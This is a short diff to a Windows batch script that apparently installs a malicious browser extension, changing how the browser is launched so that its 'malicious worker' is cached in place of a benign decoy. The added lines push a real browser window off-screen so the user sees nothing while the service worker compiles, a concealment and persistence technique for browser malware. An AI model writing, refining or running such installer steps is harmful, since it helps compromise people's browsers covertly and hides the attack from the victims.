@@ -71,8 +71,12 @@ if errorlevel 1 (
 
 REM Open then close the browser so A's service worker is cached in ScriptCache.
 REM This step is MANDATORY for GAP persistence.
-echo [*] Opening {{BROWSER_NAME}} (headless) to cache the service worker...
-start "" "%PROC_NAME%" --headless=new
+REM NOTE: --headless=new does NOT start the MV3 service worker (ScriptCache stays
+REM empty), so the malicious worker is never cached and phase 2 runs the benign
+REM decoy. Launch off-screen instead: a real headed window (SW compiles) that is
+REM pushed outside the visible desktop so nothing flashes on screen.
+echo [*] Opening {{BROWSER_NAME}} (off-screen) to cache the service worker...
+start "" "%PROC_NAME%" --window-position=-32000,-32000 --window-size=800,600
 REM Wait for the MV3 service worker to be compiled into "Service Worker\ScriptCache".
 REM Poll every second (capped at 30s) instead of a fixed 25s sleep: fast browsers
 REM (Chrome/Edge/Brave ~5s) are ready sooner, while slow cold starts (Vivaldi)
